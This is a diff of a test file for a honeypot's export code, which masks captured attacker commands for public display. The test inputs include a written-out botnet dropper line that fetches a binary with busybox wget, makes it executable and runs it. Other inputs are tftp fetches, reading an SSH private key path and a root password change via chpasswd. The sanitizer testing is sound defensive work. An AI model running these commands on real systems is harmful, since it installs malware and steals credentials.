@@ -29,18 +29,86 @@ def test_public_command_shows_the_fake_shell_vocabulary():
     assert live_export.public_command("enable") == "enable"
     assert live_export.public_command("system") == "system"
     assert live_export.public_command("shell") == "shell"
-    assert live_export.public_command("cat /proc/mounts") == "cat [arguments withheld]"
-    assert live_export.public_command("find / -type f") == "find [arguments withheld]"
+    assert live_export.public_command("cat /proc/mounts") == "cat /proc/mounts"
+    assert live_export.public_command("find / -type f") == "find / -type f"
 
 
 def test_public_command_reads_a_command_by_its_applet_name():
     # A bot that reaches an applet by path typed the same applet.
     assert (
         live_export.public_command("/bin/busybox wget http://198.51.100.9/x")
-        == "busybox [arguments withheld]"
+        == "busybox wget <url>"
     )
-    assert live_export.public_command("/bin/sh") == "sh [arguments withheld]"
-    assert live_export.public_command("./x") == "[command withheld]"
+    assert live_export.public_command("/bin/sh") == "sh"
+    assert live_export.public_command("./x") == "<program>"
+
+
+def test_public_command_reads_a_whole_dropper_line():
+    line = (
+        "cd /tmp || cd /var/run; /bin/busybox wget http://198.51.100.9:81/bins/arm7 -O arm7; "
+        "chmod 777 arm7; ./arm7 telnet"
+    )
+    assert live_export.public_command(line) == (
+        "cd /tmp || cd /var/run; busybox wget <url> -O <file>; chmod 777 <file>; <program> <text>"
+    )
+    assert live_export.public_command("cat /proc/$pid/exe") == "cat /proc/<number>/exe"
+    assert live_export.public_command("tftp -g 198.51.100.9") == "tftp -g <ip>"
+    assert live_export.public_command("ls\ncd /mnt/") == "ls; cd /mnt"
+
+
+def test_public_command_publishes_only_words_from_its_own_lists():
+    # The rule itself, not examples of it: whatever is typed, every word that
+    # comes out is one of ours or a placeholder.
+    known = (
+        live_export.PUBLIC_COMMANDS
+        | live_export.PUBLIC_FLAGS
+        | live_export.PUBLIC_WORDS
+        | live_export.PUBLIC_PATHS
+        | live_export.SHELL_WORDS
+        | {"...", "/proc/<number>/exe", "[command", "withheld]"}
+    )
+    secret = "hunter2"
+    lines = [
+        f"echo {secret}",
+        f"echo root:{secret}|chpasswd",
+        f"PASS={secret} sh",
+        f"sudo -p{secret} id",
+        f"wget http://user:{secret}@198.51.100.9/{secret}",
+        f"cat /home/{secret}/.ssh/id_rsa",
+        f'sh -c "echo {secret}; id"',
+        f"echo '{secret}",
+        f'echo "{secret}',
+        f"echo \\{secret}",
+        f"echo ${{{secret}}}",
+        f"echo $({secret})",
+        f"echo `{secret}`",
+        f"/tmp/{secret}/busybox {secret}",
+        f"cat /proc/{secret}/exe",
+        f"cat /tmp/../{secret}",
+        f"-{secret}",
+        f"ls>{secret}",
+        f"echo <url>{secret}",
+        f"{secret}\n{secret}\x00{secret}\u2028{secret}",
+        f"cat <<{secret}",
+        "busybox " + "A" * 5000 + secret,
+        "' \" \\",
+        "2001:db8::1 198.51.100.9",
+    ]
+    for line in lines:
+        shown = live_export.public_command(line)
+        assert secret not in shown, line
+        assert "198.51" not in shown and "2001" not in shown, line
+        for word in shown.replace(";", " ; ").split():
+            assert word in known or live_export._PLACEHOLDER.fullmatch(word), (line, word)
+
+
+def test_public_command_stays_quick_on_hostile_lines():
+    import time
+
+    started = time.monotonic()
+    for line in ('"' * 60000, "\\" * 60000, "'\"" * 30000, "a" * 60000, "$(" * 30000, "/" * 60000):
+        assert len(live_export.public_command(line)) < 400
+    assert time.monotonic() - started < 1
 
 
 def test_iso_timestamp_from_millis():
@@ -105,8 +173,8 @@ def test_collect_session_returns_commands_in_order(monkeypatch):
     assert session["country"] == "FR"
     assert [c["seq"] for c in session["commands"]] == [1, 2, 3, 4]
     assert session["commands"][0]["command"] == "uname -a"
-    assert session["commands"][1]["command"] == "cd [arguments withheld]"
-    assert session["commands"][3]["command"] == "[command withheld]"
+    assert session["commands"][1]["command"] == "cd /tmp; wget <url>"
+    assert session["commands"][3]["command"] == "<program>"
 
 
 def test_collect_session_labels_the_service_and_masks_the_address(monkeypatch):
@@ -415,10 +483,10 @@ def test_build_merges_rows_that_read_identically_on_the_page():
             "tries": 10,
         },
     ]
-    # The two technique-less "[command withheld]" rows merge; the same
+    # The two technique-less "<program>" rows merge; the same
     # label with a technique, and without one, stay separate rows.
     assert payload["commands"] == [
-        {"label": "[command withheld]", "value": 8},
+        {"label": "<program>", "value": 8},
         {
             "label": "uname -a",
             "value": 4,
@@ -529,7 +597,7 @@ def test_build_withholds_private_values_even_if_repeated():
     payload = live_export.build(results, None)
     assert payload["recent"][0]["username"] == "[username withheld]"
     assert payload["recent"][0]["password"] == ""
-    assert payload["recent"][0]["command"] == "echo [arguments withheld]"
+    assert payload["recent"][0]["command"] == "echo <text>"
     assert all(row["label"] != "private-secret" for row in payload["passwords"])
 
 
@@ -674,8 +742,9 @@ def test_readable_lines_ignores_withheld_commands_and_repeats():
     session = {
         "commands": [
             {"command": "[command withheld]"},
-            {"command": "busybox [arguments withheld]"},
-            {"command": "busybox [arguments withheld]"},
+            {"command": "<program> <text>"},
+            {"command": "busybox wget <url>"},
+            {"command": "busybox wget <url>"},
             {"command": "uname -a"},
         ]
     }
